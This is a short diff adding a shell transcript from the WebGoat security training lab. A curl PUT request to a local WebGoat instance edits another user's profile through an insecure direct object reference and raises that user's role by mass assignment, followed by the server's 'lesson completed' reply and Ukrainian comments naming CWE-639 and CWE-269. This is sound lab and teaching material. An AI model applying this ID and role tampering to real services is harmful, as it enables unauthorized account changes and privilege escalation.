@@ -1,0 +1,14 @@
+$ curl -s -b jar.txt -X PUT -H 'Content-Type: application/json' \
+      -d '{"role":1,"color":"red","userId":"2342388"}' \
+      http://127.0.0.1:18080/WebGoat/IDOR/profile/2342388
+{
+  "lessonCompleted" : true,
+  "feedback" : "Well done, you have modified someone else's
+              profile (as displayed below)",
+  "output" : "{role=1, color=red, size=large, name=Buffalo Bill,
+              userId=2342388}",
+  "assignment" : "IDOREditOtherProfile"
+}
+
+# поле 'role' прийнято від КЛІЄНТА (mass assignment) – чужий
+# профіль змінено і роль підвищено до 1 (CWE-639 + CWE-269)
